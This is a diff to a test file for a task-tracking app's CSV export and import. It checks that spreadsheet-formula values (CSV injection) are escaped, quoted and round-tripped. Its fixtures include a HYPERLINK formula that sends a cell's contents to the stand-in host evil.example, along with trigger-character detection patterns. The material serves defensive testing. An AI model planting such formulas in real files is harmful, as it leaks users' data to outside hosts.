@@ -12,19 +12,25 @@ const NASTY = {
   column: "-2+3",
   task: '=HYPERLINK("https://evil.example/?"&A1,"Open")',
 };
+// Splits into its own cell in Excel with a `;` list separator unless quoted.
+const SEMICOLON = "x;=1+1;";
 
 describe("csvCell", () => {
   it.each([
-    ["=1+1", "'=1+1"],
-    ["+1", "'+1"],
-    ["-1", "'-1"],
-    ["@x", "'@x"],
-    ["\tx", "'\tx"],
-    ["'=x", "''=x"],
-    ["plain", "plain"],
+    ["=1+1", `"'=1+1"`],
+    ["+1", `"'+1"`],
+    ["-1", `"'-1"`],
+    ["@x", `"'@x"`],
+    ["\tx", `"'\tx"`],
+    [" =1", `"' =1"`],
+    ["\n=1", `"'\n=1"`],
+    ["＝1+1", `"'＝1+1"`],
+    ["'=x", `"''=x"`],
+    ["plain", '"plain"'],
     ["a,b", '"a,b"'],
+    ["x;=1+1;", '"x;=1+1;"'],
     ['=a"b', `"'=a""b"`],
-    ["it's", "it's"],
+    ["it's", `"it's"`],
   ])("%j -> %j and back", (value, cell) => {
     expect(csvCell(value)).toBe(cell);
     expect(fromCsvCell(parseCsv(`${csvCell(value)}\n`)[0][0])).toBe(value);
@@ -59,10 +65,20 @@ describe("CSV exports", () => {
       as: owner,
       body: { started_at: "2026-11-02T09:00:00.000Z", ended_at: "2026-11-02T10:30:00.000Z" },
     });
+    const semi = await ok("/api/tasks", {
+      method: "POST",
+      as: owner,
+      body: { column_id: column.column.id, title: SEMICOLON },
+    });
+    await ok(`/api/tasks/${semi.task.id}/time-entries`, {
+      method: "POST",
+      as: owner,
+      body: { started_at: "2026-11-03T09:00:00.000Z", ended_at: "2026-11-03T10:00:00.000Z" },
+    });
 
     const noCellStartsWithTrigger = (csv: string) => {
       for (const row of parseCsv(csv)) {
-        for (const cell of row) expect(cell, `cell ${JSON.stringify(cell)}`).not.toMatch(/^[=+\-@\t\r]/);
+        for (const cell of row) expect(cell, `cell ${JSON.stringify(cell)}`).not.toMatch(/^[\s=+\-@＝＋－＠]/);
       }
     };
 
@@ -72,13 +88,15 @@ describe("CSV exports", () => {
     );
     expect(timesheet.status).toBe(200);
     noCellStartsWithTrigger(timesheet.text);
+    expect(timesheet.text).toContain(`"${SEMICOLON}"`);
     const tsRow = parseCsv(timesheet.text).find((r) => r[0] === "2026-11-02")!;
     expect(tsRow.slice(1, 4).map(fromCsvCell)).toEqual([NASTY.client, NASTY.board, NASTY.task]);
 
     const backup = await api("/api/time-entries/export", { as: owner });
     expect(backup.status).toBe(200);
     noCellStartsWithTrigger(backup.text);
-    const bRow = parseCsv(backup.text)[1];
+    expect(backup.text).toContain(`"${SEMICOLON}"`);
+    const bRow = parseCsv(backup.text).find((r) => fromCsvCell(r[3]) === NASTY.task)!;
     expect(bRow.slice(1, 4).map(fromCsvCell)).toEqual([NASTY.board, NASTY.column, NASTY.task]);
 
     // Round trip: import the backup into a fresh account; the names come back as written
@@ -88,11 +106,21 @@ describe("CSV exports", () => {
     const other = await register("csv-injection-import@example.test");
     const csv = backup.text.replace(/^[^,\n]*,/gm, ",").replace(/^,/, "entry_id,");
     const res = await ok("/api/time-entries/import", { method: "POST", as: other, body: { csv } });
-    expect(res.imported).toBe(1);
+    expect(res.imported).toBe(2);
     const boards = (await ok("/api/boards", { as: other })).boards as { id: string; name: string }[];
     const restored = boards.find((b) => b.name === NASTY.board);
     expect(restored, "board name round-trips").toBeTruthy();
     const full = await ok(`/api/boards/${restored!.id}`, { as: other });
     expect(JSON.stringify(full)).toContain(JSON.stringify(NASTY.task));
+    expect(JSON.stringify(full)).toContain(JSON.stringify(SEMICOLON));
+
+    // The timesheet export (with its TOTAL and AMOUNT rows) imports without problems.
+    const third = await register("csv-injection-timesheet@example.test");
+    const tsImport = await ok("/api/time-entries/import", {
+      method: "POST",
+      as: third,
+      body: { csv: timesheet.text, dry_run: true },
+    });
+    expect(tsImport.problems ?? []).toEqual([]);
   });
 });
